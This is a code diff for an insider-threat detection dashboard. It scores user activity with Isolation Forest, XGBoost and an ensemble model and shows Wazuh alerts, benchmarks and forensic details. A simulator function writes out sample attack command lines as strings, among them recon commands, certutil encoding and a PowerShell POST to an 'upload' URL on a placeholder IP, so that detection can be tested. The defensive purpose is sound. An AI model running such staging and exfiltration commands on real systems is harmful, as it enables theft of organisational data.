+  if (failed >= 3) {
+    cmds.push(`Failed Logon 4625 (x${Math.round(failed)}) -> net.exe use \\\\WIN-SIM-VM01\\IPC$`);
+    rules.push("60122 (Logon Failure 4625)");
+  }
+  if (adminAct >= 4 && prof === "General_Staff") {
+    cmds.push("cmd.exe /c whoami /all & net localgroup administrators");
+    cmds.push('powershell.exe -NoP -Command "Get-Acl C:\\Shares\\Restricted | Format-List"');
+    rules.push("67027 (Process Created 4688)", "92036 (Discovery Command)");
+  } else if (adminAct >= 6 && prof === "Privileged_Staff") {
+    cmds.push("tasklist.exe /svc", "mmc.exe compmgmt.msc");
+    rules.push("60107 (Special Privileges Assigned 4672)");
+  }
+  if (docAct >= 6 && (offHours > 0 || adminAct >= 2)) {
+    cmds.push(`Audit Object Access Denied (EID 4663) on C:\\Restricted\\Gaji_2026.xlsx`);
+    cmds.push(`tar.exe -a -cf C:\\Temp\\staging_docs.zip C:\\Users\\${uid}\\Documents\\*.pdf`);
+    rules.push("60109 (Object Access Denied)", "92039 (Archive Staging Activity)");
+  }
+  if (offHours >= 15 && adminAct >= 7 && failed === 0) {
+    cmds.push("schtasks.exe /query /fo LIST /v");
+    cmds.push("certutil.exe -encode C:\\Temp\\rekap.csv C:\\Temp\\rekap.b64");
+    cmds.push("powershell.exe Invoke-WebRequest -Uri http://198.51.100.42:8080/upload -Method POST");
+    rules.push("92036 (Scheduled Task Recon)", "92041 (Suspicious Outbound HTTP)");
+  }
+  if (privLogon >= 1 && rules.length === 0) {
+    rules.push("60107 (Special Privileges Assigned 4672)");
+  }
+  if (cmds.length === 0) {
+    const base = USER_BASELINES[uid] || USER_BASELINES.user_02;
+    return { cmdline: base.cmdline, rules: base.rules };
+  }
+  return { cmdline: cmds.join(" | "), rules: [...new Set(rules)] };
+}
+
+function initFeaturesForm() {
+  const grid = document.getElementById("features-form-grid");
+  if (!grid) return;
+  grid.innerHTML = "";
+  FEATURE_META.forEach(f => {
+    const wrap = document.createElement("label");
+    wrap.className = "block";
+    const roAttr = f.readonly ? 'readonly tabindex="-1"' : "";
+    const roCls = f.readonly ? "bg-slate-100 text-blue-700 cursor-not-allowed border-dashed border-slate-300" : "";
+    wrap.innerHTML = `
+      <span class="panel-sub mono block truncate" title="${f.label}">${f.label}</span>
+      <input type="number" step="${f.step}" id="feat-${f.key}" value="${f.def}" ${roAttr} class="field w-full mt-1.5 mono ${roCls}" />
+    `;
+    grid.appendChild(wrap);
+  });
+
+  ["total_events", "unique_processes", "admin_action_count", "doc_action_count"].forEach(k => {
+    document.getElementById(`feat-${k}`)?.addEventListener("input", recalculateSimulatorRatios);
+  });
+
+  document.getElementById("inp-user-id")?.addEventListener("change", e => {
+    const uid = e.target.value;
+    document.getElementById("inp-profile").value = uid === "user_03" ? "Privileged_Staff" : "General_Staff";
+    updateUserBaselineCard(uid);
+  });
+
+  document.getElementById("preset-user-baseline")?.addEventListener("change", e => {
+    const uid = e.target.value;
+    if (uid && USER_BASELINES[uid]) {
+      applyPresetObject(USER_BASELINES[uid], `Baseline ${uid}`);
+    }
+  });
+
+  document.querySelectorAll(".preset-btn").forEach(btn => {
+    btn.addEventListener("click", () => {
+      const key = btn.getAttribute("data-preset");
+      applyPresetObject(PRESETS[key], btn.textContent);
+    });
+  });
+
+  document.getElementById("btn-synth-cli")?.addEventListener("click", () => {
+    const synth = synthesizeCommandLineFromFeatures();
+    document.getElementById("inp-cmdline").value = synth.cmdline;
+    document.getElementById("inp-rules").value = synth.rules.join(", ");
+    showToast("Command line & Wazuh rules disintesis dari nilai fitur.", "info");
+  });
+}
+
+// ============================================================================
+// 3. HEALTH & BENCHMARK BAB 4
+// ============================================================================
+async function fetchHealth() {
+  const apiText = document.getElementById("status-api");
+  const apiDot = document.getElementById("dot-api");
+  const tgText = document.getElementById("status-tg");
+  const tgDot = document.getElementById("dot-tg");
+
+  try {
+    const res = await fetch(`${API_BASE}/health`);
+    const data = await res.json();
+    if (apiText) apiText.textContent = `API · ${data.version || "v3.0"} (${data.status || "ok"})`;
+    if (apiDot) apiDot.style.background = "#10b981";
+
+    if (data.telegram_configured) {
+      if (tgText) tgText.textContent = "Telegram · Ready";
+      if (tgDot) tgDot.style.background = "#2563eb";
+    } else {
+      if (tgText) tgText.textContent = "Telegram · Unconfigured";
+      if (tgDot) tgDot.style.background = "#d97706";
+    }
+  } catch (e) {
+    if (apiText) apiText.textContent = "API · Offline";
+    if (apiDot) apiDot.style.background = "#dc2626";
+    if (tgText) tgText.textContent = "Telegram · --";
+    if (tgDot) tgDot.style.background = "#94a3b8";
+  }
+}
+
+function populateBenchmarkTable(tbodyId, metricBlock) {
+  const tbody = document.getElementById(tbodyId);
+  if (!tbody || !metricBlock) return;
+
+  const rows = [
+    { key: "isolation_forest", label: "Isolation Forest (@78.5)", color: "#059669" },
+    { key: "xgboost", label: "XGBoost (@50.0)", color: "#d97706" },
+    { key: "hybrid_ensemble", label: "Hybrid Ensemble (@78.5)", color: "#2563eb" }
+  ];
+
+  tbody.innerHTML = "";
+  rows.forEach(r => {
+    const m = metricBlock[r.key];
+    if (!m) return;
+    const tr = document.createElement("tr");
+    tr.innerHTML = `
+      <td class="font-semibold" style="color:${r.color}">${escapeHtml(r.label)}</td>
+      <td>${(m.precision * 100).toFixed(2)}%</td>
+      <td>${(m.recall * 100).toFixed(2)}%</td>
+      <td class="font-semibold text-slate-900">${(m.f1_score * 100).toFixed(2)}%</td>
+      <td>${(m.fpr * 100).toFixed(2)}%</td>
+      <td class="text-emerald-600 font-semibold">${Number(m.pr_auc).toFixed(4)}</td>
+      <td class="text-slate-500">${m.TP}/${m.FP}/${m.FN}/${m.TN}</td>
+    `;
+    tbody.appendChild(tr);
+  });
+}
+
+async function fetchModelsComparison() {
+  try {
+    const res = await apiFetch(`${API_BASE}/models/comparison`);
+    if (!res.ok) throw new Error(`HTTP ${res.status}`);
+    const data = await res.json();
+
+    const overall = data.metrics?.overall_test_comparison || {};
+    const knownABC = data.metrics?.known_scenarios_abc_comparison || {};
+    const zeroDayD = data.metrics?.zero_day_scenario_d_comparison || {};
+    const gw = data.metrics?.optimal_grid_search_weights || data.ensemble_weights || {};
+
+    if (overall.hybrid_ensemble && overall.hybrid_ensemble.pr_auc !== undefined) {
+      document.getElementById("kpi-prauc").textContent = Number(overall.hybrid_ensemble.pr_auc).toFixed(4);
+    }
+
+    const gwEl = document.getElementById("badge-grid-weights");
+    if (gwEl) {
+      const ew = data.ensemble_weights || {};
+      const w1 = gw.w1 ?? ew.w1_known_xgb ?? 0.85;
+      const w2 = gw.w2 ?? ew.w2_novel_if ?? 0.65;
+      const wcMax = ew.w_convergent_max ?? 0.75;
+      const wcMin = ew.w_convergent_min ?? 0.25;
+      gwEl.textContent = `5-Gate: Conv=${wcMax}/${wcMin} · w1=${w1} · w2=${w2} · @78.5`;
+    }
+
+    populateBenchmarkTable("tbody-comparison", overall);
+    populateBenchmarkTable("tbody-known-abc", knownABC);
+    populateBenchmarkTable("tbody-zeroday-d", zeroDayD);
+
+    cachedComparisonOverall = overall;
+    perWindowTestPredictions = data.metrics?.per_window_test_predictions || [];
+    benchmarkLoaded = true;
+
+    updateDynamicThresholdSimulator();
+
+    const benchView = document.getElementById("view-benchmark");
+    if (benchView && !benchView.classList.contains("hidden")) {
+      renderComparisonChart(overall);
+    }
+  } catch (e) {
+    console.error("Failed loading model comparison:", e);
+    const tbody = document.getElementById("tbody-comparison");
+    if (tbody && !benchmarkLoaded) {
+      tbody.innerHTML = `<tr><td colspan="7" class="text-center text-red-600 py-8">Gagal memuat data benchmark dari ${escapeHtml(API_BASE)}/models/comparison (${escapeHtml(e.message)}). Pastikan Backend :8000 aktif lalu tekan Muat Ulang.</td></tr>`;
+    }
+  }
+}
+
+function renderComparisonChart(overall) {
+  const canvas = document.getElementById("comparisonChart");
+  const benchView = document.getElementById("view-benchmark");
+  if (!canvas || !overall || (benchView && benchView.classList.contains("hidden"))) return;
+
+  const mIF = overall.isolation_forest || {};
+  const mXGB = overall.xgboost || {};
+  const mENS = overall.hybrid_ensemble || {};
+
+  const labels = ["Precision (%)", "Recall (%)", "F1-Score (%)", "PR-AUC (x100)"];
+  const dsIF = [(mIF.precision || 0) * 100, (mIF.recall || 0) * 100, (mIF.f1_score || 0) * 100, (mIF.pr_auc || 0) * 100];
+  const dsXGB = [(mXGB.precision || 0) * 100, (mXGB.recall || 0) * 100, (mXGB.f1_score || 0) * 100, (mXGB.pr_auc || 0) * 100];
+  const dsENS = [(mENS.precision || 0) * 100, (mENS.recall || 0) * 100, (mENS.f1_score || 0) * 100, (mENS.pr_auc || 0) * 100];
+
+  if (comparisonChartInstance) {
+    if (comparisonChartInstance.width === 0 || comparisonChartInstance.height === 0) {
+      comparisonChartInstance.destroy();
+      comparisonChartInstance = null;
+    } else {
+      comparisonChartInstance.data.datasets[0].data = dsIF;
+      comparisonChartInstance.data.datasets[1].data = dsXGB;
+      comparisonChartInstance.data.datasets[2].data = dsENS;
+      comparisonChartInstance.update("none");
+      comparisonChartInstance.resize();
+      return;
+    }
+  }
+
+  const ctx = canvas.getContext("2d");
+  comparisonChartInstance = new Chart(ctx, {
+    type: "bar",
+    data: {
+      labels,
+      datasets: [
+        { label: "Isolation Forest", data: dsIF, backgroundColor: "#10b981", borderRadius: 6 },
+        { label: "XGBoost", data: dsXGB, backgroundColor: "#f59e0b", borderRadius: 6 },
+        { label: "Hybrid Ensemble", data: dsENS, backgroundColor: "#2563eb", borderRadius: 6 }
+      ]
+    },
+    options: {
+      responsive: true,
+      maintainAspectRatio: false,
+      animation: false,
+      plugins: {
+        legend: { labels: { color: "#334155", font: { size: 12 }, usePointStyle: true, pointStyle: "circle", boxWidth: 7, boxHeight: 7, padding: 16 } },
+        tooltip: {
+          backgroundColor: "#ffffff",
+          borderColor: "#cbd5e1",
+          borderWidth: 1,
+          padding: 12,
+          cornerRadius: 10,
+          titleColor: "#0f172a",
+          bodyColor: "#334155"
+        }
+      },
+      scales: {
+        x: { ticks: { color: "#64748b", font: { size: 11.5 } }, grid: { color: "#f1f5f9" } },
+        y: { min: 0, max: 105, ticks: { color: "#64748b", font: { size: 11.5 } }, grid: { color: "#e2e8f0" } }
+      }
+    }
+  });
+}
+
+function updateDynamicThresholdSimulator() {
+  const slider = document.getElementById("threshold-slider");
+  const valLabel = document.getElementById("threshold-value-label");
+  const modelSel = document.getElementById("sim-bench-model");
+  if (!slider || !valLabel) return;
+
+  const th = parseFloat(slider.value || "78.5");
+  const scoreKey = modelSel ? modelSel.value : "s_ensemble";
+  valLabel.textContent = th.toFixed(1);
+
+  document.querySelectorAll(".th-preset-btn").forEach(btn => {
+    const pVal = parseFloat(btn.getAttribute("data-th"));
+    btn.classList.toggle("btn-primary", Math.abs(pVal - th) < 0.05);
+  });
+
+  if (!perWindowTestPredictions || perWindowTestPredictions.length === 0) return;
+
+  let tp = 0, fp = 0, fn = 0, tn = 0;
+  perWindowTestPredictions.forEach(row => {
+    const gt = Number(row.is_anomaly) === 1;
+    const score = Number(row[scoreKey] ?? 0);
+    const pred = score >= th;
+    if (pred && gt) tp++;
+    else if (pred && !gt) fp++;
+    else if (!pred && gt) fn++;
+    else tn++;
+  });
+
+  const prec = tp + fp > 0 ? tp / (tp + fp) : 0;
+  const rec = tp + fn > 0 ? tp / (tp + fn) : 0;
+  const f1 = prec + rec > 0 ? (2 * prec * rec) / (prec + rec) : 0;
+  const fpr = fp + tn > 0 ? fp / (fp + tn) : 0;
+
+  document.getElementById("sim-prec").textContent = `${(prec * 100).toFixed(2)}%`;
+  document.getElementById("sim-rec").textContent = `${(rec * 100).toFixed(2)}%`;
+  document.getElementById("sim-f1").textContent = `${(f1 * 100).toFixed(2)}%`;
+  document.getElementById("sim-fpr").textContent = `${(fpr * 100).toFixed(2)}%`;
+  document.getElementById("cm-tp").textContent = String(tp);
+  document.getElementById("cm-fp").textContent = String(fp);
+  document.getElementById("cm-fn").textContent = String(fn);
+  document.getElementById("cm-tn").textContent = String(tn);
+
+  const noteEl = document.getElementById("sim-tradeoff-note");
+  if (noteEl) {
+    noteEl.innerHTML =
+      `Menangkap <strong>${tp}/${tp + fn}</strong> serangan aktual dengan <strong>${fp}</strong> false alarm dari ${fp + tn} jendela normal ` +
+      `(Precision <strong>${(prec * 100).toFixed(1)}%</strong> vs Recall <strong>${(rec * 100).toFixed(1)}%</strong>).`;
+  }
+}
+
+// ============================================================================
+// 4. GRAFIK TIMELINE & SEVERITY DONUT (ZERO-RESTART HOVER)
+// ============================================================================
+function buildModelButtonStyles() {
+  document.querySelectorAll(".model-btn").forEach(b => {
+    const m = b.getAttribute("data-model");
+    if (m === activeModelFilter) {
+      b.className = "model-btn px-3.5 h-8 text-xs rounded-lg bg-white text-blue-600 font-semibold shadow-xs border border-slate-200 transition cursor-pointer";
+    } else {
+      b.className = "model-btn px-3.5 h-8 text-xs rounded-lg text-slate-500 hover:text-slate-900 transition cursor-pointer";
+    }
+  });
+}
+
+function applyAllFiltersAndRedraw(forceCharts = false) {
+  syncSeverityChip();
+  const baseItems = getBaseFilteredItems();
+  const filteredItems = getFilteredItems();
+
+  document.getElementById("kpi-windows").textContent = filteredItems.length;
+  document.getElementById("kpi-alerts").textContent = filteredItems.filter(
+    it => it.severity_level === "WARNING" || it.severity_level === "CRITICAL"
+  ).length;
+
+  updateTimelineChart(filteredItems, forceCharts);
+  // Severity chart selalu menghitung distribusi dari baseItems agar user bisa berpindah irisan
+  updateSeverityChart(baseItems, forceCharts);
+  renderForensicsTable();
+}
+
+function updateTimelineChart(items, forceUpdate = false) {
+  const canvas = document.getElementById("timelineChart");
+  if (!canvas) return;
+
+  const sig = JSON.stringify({
+    m: activeModelFilter,
+    sev: document.getElementById("forensic-sev-filter")?.value || "ALL",
+    len: items.length,
+    firstId: items[0]?.evaluation_id,
+    lastId: items[items.length - 1]?.evaluation_id,
+    lastScore: items[items.length - 1]?.ensemble_risk_score
+  });
+
+  if (!forceUpdate && timelineChartInstance && sig === lastTimelineSig) {
+    return;
+  }
+  lastTimelineSig = sig;
+
+  const labels = items.map((it, idx) => {
+    const ts = formatCompactTime(it.window_start);
+    return ts ? `${ts} · ${it.user_id}` : `#${idx + 1} ${it.user_id}`;
+  });
+  const ensData = items.map(it => it.ensemble_risk_score);
+  const ifData = items.map(it => it.if_risk_score);
+  const xgbData = items.map(it => it.xgb_risk_score);
+
+  const lineP90 = items.map(() => 65.0);
+  const lineP95 = items.map(() => 78.5);
+  const lineP99 = items.map(() => 91.2);
+
+  const showEns = activeModelFilter === "all" || activeModelFilter === "ensemble";
+  const showIF = activeModelFilter === "all" || activeModelFilter === "iforest";
+  const showXGB = activeModelFilter === "all" || activeModelFilter === "xgboost";
+
+  const pointColors = items.map(it => {
+    if (it.severity_level === "CRITICAL") return "#ef4444";
+    if (it.severity_level === "WARNING") return "#f97316";
+    if (it.severity_level === "NOTICE") return "#f59e0b";
+    return "#2563eb";
+  });
+
+  if (timelineChartInstance) {
+    const ch = timelineChartInstance;
+    ch.data.labels = labels;
+    ch.data.datasets[0].data = ensData;
+    ch.data.datasets[0].hidden = !showEns;
+    ch.data.datasets[0].pointBackgroundColor = pointColors;
+
+    ch.data.datasets[1].data = ifData;
+    ch.data.datasets[1].hidden = !showIF;
+
+    ch.data.datasets[2].data = xgbData;
+    ch.data.datasets[2].hidden = !showXGB;
+
+    ch.data.datasets[3].data = lineP90;
+    ch.data.datasets[4].data = lineP95;
+    ch.data.datasets[5].data = lineP99;
+
+    ch.update("none");
+    return;
+  }
+
+  const ctx = canvas.getContext("2d");
+  timelineChartInstance = new Chart(ctx, {
+    type: "line",
+    data: {
+      labels,
+      datasets: [
+        {
+          label: "Hybrid Ensemble",
+          data: ensData,
+          hidden: !showEns,
+          borderColor: "#2563eb",
+          backgroundColor: "rgba(37, 99, 235, 0.08)",
+          pointBackgroundColor: pointColors,
+          pointBorderColor: "#ffffff",
+          pointBorderWidth: 1.5,
+          pointRadius: 4,
+          pointHoverRadius: 6.5,
+          borderWidth: 2.2,
+          tension: 0.25,
+          fill: true
+        },
+        {
+          label: "Isolation Forest",
+          data: ifData,
+          hidden: !showIF,
+          borderColor: "#10b981",
+          borderWidth: 1.6,
+          pointRadius: 2,
+          pointHoverRadius: 5,
+          tension: 0.25,
+          fill: false
+        },
+        {
+          label: "XGBoost",
+          data: xgbData,
+          hidden: !showXGB,
+          borderColor: "#f59e0b",
+          borderWidth: 1.6,
+          pointRadius: 2,
+          pointHoverRadius: 5,
+          tension: 0.25,
+          fill: false
+        },
+        {
+          label: "Notice (65.0)",
+          data: lineP90,
+          borderColor: "rgba(217, 119, 6, 0.45)",
+          borderDash: [4, 4],
+          borderWidth: 1.2,
+          pointRadius: 0,
+          pointHoverRadius: 0,
+          fill: false
+        },
+        {
+          label: "Warning (78.5)",
+          data: lineP95,
+          borderColor: "rgba(234, 88, 12, 0.6)",
+          borderDash: [5, 4],
+          borderWidth: 1.3,
+          pointRadius: 0,
+          pointHoverRadius: 0,
+          fill: false
+        },
+        {
+          label: "Critical (91.2)",
+          data: lineP99,
+          borderColor: "rgba(220, 38, 38, 0.65)",
+          borderDash: [3, 3],
+          borderWidth: 1.3,
+          pointRadius: 0,
+          pointHoverRadius: 0,
+          fill: false
+        }
+      ]
+    },
+    options: {
+      responsive: true,
+      maintainAspectRatio: false,
+      animation: false,
+      interaction: { mode: "index", intersect: false },
+      onClick: (_evt, elements) => {
+        if (elements && elements.length > 0) {
+          const idx = elements[0].index;
+          const filtered = getFilteredItems();
+          const item = filtered[idx];
+          if (item) openFlyout(item);
+        }
+      },
+      plugins: {
+        legend: {
+          labels: { color: "#334155", font: { size: 12 }, usePointStyle: true, pointStyle: "circle", boxWidth: 7, boxHeight: 7, padding: 16 }
+        },
+        tooltip: {
+          backgroundColor: "#ffffff",
+          borderColor: "#cbd5e1",
+          borderWidth: 1,
+          padding: 12,
+          cornerRadius: 10,
+          titleColor: "#0f172a",
+          bodyColor: "#334155",
+          callbacks: {
+            afterBody: ctxArr => {
+              const idx = ctxArr[0]?.dataIndex;
+              const filtered = getFilteredItems();
+              const it = filtered[idx];
+              if (!it) return "";
+              return [
+                `Risiko : ${it.severity_level}`,
+                `Sumber : ${it.detection_source}`,
+                `Waktu  : ${it.window_start}`
+              ];
+            }
+          }
+        }
+      },
+      scales: {
+        x: {
+          ticks: { color: "#64748b", font: { size: 11 }, maxTicksLimit: 10, maxRotation: 0 },
+          grid: { color: "#f1f5f9" }
+        },
+        y: {
+          min: 0,
+          max: 102,
+          ticks: { color: "#64748b", font: { size: 11.5 } },
+          grid: { color: "#e2e8f0" }
+        }
+      }
+    }
+  });
+}
+
+function updateSeverityChart(items, forceUpdate = false) {
+  const canvas = document.getElementById("severityChart");
+  if (!canvas) return;
+
+  const counts = { NORMAL: 0, NOTICE: 0, WARNING: 0, CRITICAL: 0 };
+  items.forEach(it => {
+    const k = it.severity_level || "NORMAL";
+    if (counts[k] !== undefined) counts[k] += 1;
+  });
+
+  const dataArr = [counts.NORMAL, counts.NOTICE, counts.WARNING, counts.CRITICAL];
+  const sig = dataArr.join(",");
+  if (!forceUpdate && severityChartInstance && sig === lastSeveritySig) {
+    return;
+  }
+  lastSeveritySig = sig;
+
+  if (severityChartInstance) {
+    severityChartInstance.data.datasets[0].data = dataArr;
+    severityChartInstance.update("none");
+    return;
+  }
+
+  const ctx = canvas.getContext("2d");
+  severityChartInstance = new Chart(ctx, {
+    type: "doughnut",
+    data: {
+      labels: ["Normal (<65)", "Notice (65–78.5)", "Warning (78.5–91.2)", "Critical (>=91.2)"],
+      datasets: [
+        {
+          data: dataArr,
+          backgroundColor: ["#10b981", "#f59e0b", "#f97316", "#ef4444"],
+          borderColor: "#ffffff",
+          borderWidth: 3
+        }
+      ]
+    },
+    options: {
+      responsive: true,
+      maintainAspectRatio: false,
+      animation: false,
+      cutout: "66%",
+      onClick: (_evt, elements) => {
+        if (!elements || elements.length === 0) return;
+        const idx = elements[0].index;
+        const targetSev = SEVERITY_ORDER[idx];
+        const sel = document.getElementById("forensic-sev-filter");
+        if (!sel || !targetSev) return;
+        sel.value = sel.value === targetSev ? "ALL" : targetSev;
+        applyAllFiltersAndRedraw(true);
+      },
+      plugins: {
+        legend: {
+          position: "bottom",
+          labels: { color: "#334155", font: { size: 12 }, usePointStyle: true, pointStyle: "circle", boxWidth: 7, boxHeight: 7, padding: 16 }
+        },
+        tooltip: {
+          backgroundColor: "#ffffff",
+          borderColor: "#cbd5e1",
+          borderWidth: 1,
+          padding: 12,
+          cornerRadius: 10,
+          titleColor: "#0f172a",
+          bodyColor: "#334155"
+        }
+      }
+    }
+  });
+}
+
+// ============================================================================
+// 5. FLYOUT DOCUMENT DETAILS & TABEL EVENTS (DISCOVER)
+// ============================================================================
+function populateFlyout(item) {
+  if (!item) return;
+
+  const itemAgent = item.agent_id || item.host_assigned || "WIN-SIM-VM01";
+  const itemOs = String(item.os_type || "windows").toUpperCase();
+  const itemBState = item.baseline_state_at_eval ? ` · Baseline:${item.baseline_state_at_eval}` : "";
+  document.getElementById("insp-meta").textContent =
+    `${item.evaluation_id} · ${itemAgent} [${itemOs}] · ${item.user_id} (${item.profile_baseline || "-"})${itemBState} · ${item.window_start}`;
+
+  const badge = document.getElementById("insp-badge");
+  badge.className = sevBadgeClass(item.severity_level);
+  badge.textContent = item.severity_level;
+
+  document.getElementById("insp-ens").textContent = Number(item.ensemble_risk_score).toFixed(2);
+  document.getElementById("insp-if").textContent = Number(item.if_risk_score).toFixed(2);
+  document.getElementById("insp-xgb").textContent = Number(item.xgb_risk_score).toFixed(2);
+  document.getElementById("insp-source").textContent = item.detection_source || "--";
+
+  const fe = item.forensic_evidence || {};
+  const rulesWrap = document.getElementById("insp-rules");
+  rulesWrap.innerHTML = "";
+  (fe.triggered_wazuh_rules || []).forEach(r => {
+    const sp = document.createElement("span");
+    sp.className = "mono text-[11px] px-2.5 py-0.5 rounded-full bg-slate-100 border border-slate-200 text-slate-700";
+    sp.textContent = r;
+    rulesWrap.appendChild(sp);
+  });
+
+  const mitreWrap = document.getElementById("insp-mitre");
+  const isElevatedEvent =
+    String(item.severity_level || "NORMAL").toUpperCase() !== "NORMAL" ||
+    Number(item.ensemble_risk_score || 0) >= 65.0;
+
+  if (mitreWrap) {
+    mitreWrap.innerHTML = "";
+    const mitreList = item.mitre_techniques || [];
+    if (mitreList.length === 0) {
+      if (isElevatedEvent) {
+        mitreWrap.innerHTML = `
+          <span class="mono text-[11px] px-2.5 py-0.5 rounded-full bg-amber-50 border border-amber-200 text-amber-800">STATISTICAL / BEHAVIORAL DEVIATION</span>
+          <span class="text-xs text-slate-500 w-full mt-1">Skor dipicu oleh deviasi statistik perilaku terhadap baseline profil tanpa kecocokan signature MITRE ATT&amp;CK.</span>
+        `;
+      } else {
+        mitreWrap.innerHTML = `<span class="mono text-[11px] px-2.5 py-0.5 rounded-full bg-slate-100 border border-slate-200 text-slate-500">NO MITRE SIGNATURE (BASELINE NORMAL)</span>`;
+      }
+    } else {
+      mitreList.forEach(m => {
+        const tag = document.createElement("span");
+        tag.className = "mono text-[11px] px-2.5 py-0.5 rounded-full bg-blue-50 border border-blue-200 text-blue-700";
+        tag.title = `${m.tactic} — Indikator: ${m.matched_indicator}`;
+        tag.textContent = `${m.technique_id} · ${m.name} (${m.tactic})`;
+        mitreWrap.appendChild(tag);
+      });
+    }
+  }
+
+  const ctxWrap = document.getElementById("insp-context-flags");
+  if (ctxWrap) {
+    ctxWrap.innerHTML = "";
+    const cf = item.context_flags || {};
+    const featsObj = item.features || {};
+    const totalEv = Number(cf.total_events ?? featsObj.total_events ?? 0);
+    const lowVolTh = Number(cf.low_volume_threshold ?? 10);
+    const isLowVol = cf.low_volume_ratio_context !== undefined ? Boolean(cf.low_volume_ratio_context) : (totalEv > 0 && totalEv <= lowVolTh);
+
+    if (isLowVol) {
+      const lvBadge = document.createElement("span");
+      lvBadge.className = "mono text-[11px] px-2.5 py-0.5 rounded-full bg-blue-50 border border-blue-200 text-blue-700";
+      lvBadge.title = "Volume kejadian rendah membuat fitur rasio (process_diversity / admin_ratio / doc_ratio) tampak tinggi meskipun jumlah aksi absolut kecil.";
+      lvBadge.textContent = `LOW-VOLUME RATIO CONTEXT (total_events=${totalEv} ≤ ${lowVolTh})`;
+      ctxWrap.appendChild(lvBadge);
+    }
+    if (fe.credentials_redacted) {
+      const credBadge = document.createElement("span");
+      credBadge.className = "mono text-[11px] px-2.5 py-0.5 rounded-full bg-emerald-50 border border-emerald-200 text-emerald-700";
+      credBadge.title = "Credential Scrubber aktif: parameter sensitif pada command line telah disensor menjadi [REDACTED].";
+      credBadge.textContent = "CREDENTIALS REDACTED";
+      ctxWrap.appendChild(credBadge);
+    }
+    if (item.is_quarantined) {
+      const qBadge = document.createElement("span");
+      qBadge.className = "mono text-[11px] px-2.5 py-0.5 rounded-full bg-red-50 border border-red-200 text-red-700";
+      qBadge.title = "Sanitization Gate aktif: jendela ini dikarantina dan tidak dimasukkan ke perhitungan baseline.";
+      qBadge.textContent = "SANITIZATION QUARANTINED";
+      ctxWrap.appendChild(qBadge);
+    }
+  }
+
+  const aiBox = document.getElementById("insp-ai-box");
+  const aiText = document.getElementById("insp-ai-text");
+  if (aiBox && aiText) {
+    if (item.ai_explanation_text && String(item.ai_explanation_text).trim()) {
+      aiText.textContent = item.ai_explanation_text;
+      aiBox.classList.remove("hidden");
+    } else {
+      aiBox.classList.add("hidden");
+    }
+  }
+
+  const triageCard = document.getElementById("flyout-triage-card");
+  if (triageCard) {
+    const tInfo = triageBadgeInfo(item);
+    const badgeEl = document.getElementById("triage-alert-label");
+    if (badgeEl) {
+      badgeEl.className = tInfo.cls;
+      badgeEl.textContent = tInfo.label;
+    }
+    const selEl = document.getElementById("triage-status");
+    if (selEl) {
+      const isNonNormal = String(item.severity_level || "NORMAL").toUpperCase() !== "NORMAL" || Number(item.ensemble_risk_score || 0) >= 65.0;
+      const autoOpt = selEl.querySelector('option[value="AUTO_CLEARED"]');
+      if (autoOpt) autoOpt.disabled = isNonNormal;
+      selEl.value = tInfo.code;
+    }
+    const notesEl = document.getElementById("triage-notes");
+    if (notesEl) notesEl.value = item.analyst_notes || item.alert_analyst_notes || "";
+
+    const metaEl = document.getElementById("triage-reviewed-meta");
+    if (metaEl) {
+      if (item.reviewed_by || item.reviewed_at) {
+        metaEl.textContent = `Diperiksa oleh ${item.reviewed_by || "SOC_Analyst"} · ${(item.reviewed_at || "").replace("T", " ").slice(0, 19)}`;
+      } else {
+        metaEl.textContent = `Status bawaan model (${item.severity_level}) — belum ada tinjauan manual`;
+      }
+    }
+  }
+
+  const madWrap = document.getElementById("insp-mad");
+  madWrap.innerHTML = "";
+  const madList = item.explainability_mad || [];
+  if (madList.length === 0) {
+    madWrap.innerHTML = `<div class="panel-sub">Tidak ada deviasi signifikan terhadap median profil.</div>`;
+  } else {
+    const maxZ = Math.max(...madList.map(m => Math.abs(m.robust_z_score || 0)), 5);
+    madList.forEach(m => {
+      const z = Number(m.robust_z_score || 0);
+      const pct = Math.min(100, Math.round((Math.abs(z) / maxZ) * 100));
+      const row = document.createElement("div");
+      row.className = "p-3.5 rounded-xl bg-slate-50 border border-slate-200";
+      row.innerHTML = `
+        <div class="flex justify-between text-xs mono mb-2">
+          <span class="text-slate-900 font-semibold">${escapeHtml(m.feature)}</span>
+          <span class="text-orange-700 font-medium">Z=${z.toFixed(2)} (val=${m.observed_value}, med=${m.profile_median})</span>
+        </div>
+        <div class="w-full bg-slate-200 h-1.5 rounded-full overflow-hidden">
+          <div class="bg-blue-600 h-1.5 rounded-full" style="width:${pct}%"></div>
+        </div>
+        <div class="text-xs text-slate-600 mt-2">${escapeHtml(m.reason || "")}</div>
+      `;
+      madWrap.appendChild(row);
+    });
+  }
+
+  const cmds = fe.sample_command_lines || [];
+  document.getElementById("insp-cmds").textContent =
+    cmds.length > 0 ? cmds.join("\n") : "(Tidak ada sampel command line pada jendela ini)";
+
+  const featTbody = document.getElementById("insp-features");
+  if (featTbody) {
+    featTbody.innerHTML = "";
+    const feats = item.features || {};
+    const keys = Object.keys(feats).length > 0 ? Object.keys(feats) : FEATURE_META.map(f => f.key);
+    keys.forEach(k => {
+      const val = feats[k] !== undefined ? feats[k] : "--";
+      const tr = document.createElement("tr");
+      tr.className = "kv-row";
+      tr.innerHTML = `
+        <td class="mono">${escapeHtml(k)}</td>
+        <td class="mono text-slate-900 font-medium">${escapeHtml(val)}</td>
+      `;
+      featTbody.appendChild(tr);
+    });
+  }
+
+  const jsonPre = document.getElementById("flyout-json-pre");
+  if (jsonPre) {
+    jsonPre.textContent = JSON.stringify(item, null, 2);
+  }
+}
+
+function renderForensicsTable() {
+  const tbody = document.getElementById("tbody-forensics");
+  if (!tbody) return;
+
+  const list = getFilteredItems().slice().reverse();
+
+  const countEl = document.getElementById("events-count");
+  if (countEl) countEl.textContent = String(list.length);
+
+  tbody.innerHTML = "";
+  list.forEach(it => {
+    const tr = document.createElement("tr");
+    if (selectedEvalId && it.evaluation_id === selectedEvalId) {
+      tr.classList.add("active-row");
+    }
+
+    const fe = it.forensic_evidence || {};
+    const firstCmd = (fe.sample_command_lines || [])[0] || "";
+    const desc = firstCmd ? `${it.detection_source} — ${firstCmd}` : `${it.detection_source}`;
+    const rules = (fe.triggered_wazuh_rules || []).join(", ") || "-";
+    const isElevRow =
+      String(it.severity_level || "NORMAL").toUpperCase() !== "NORMAL" ||
+      Number(it.ensemble_risk_score || 0) >= 65.0;
+    const cfRow = it.context_flags || {};
+    const totalEvRow = Number(cfRow.total_events ?? (it.features || {}).total_events ?? 0);
+    const lowVolThRow = Number(cfRow.low_volume_threshold ?? 10);
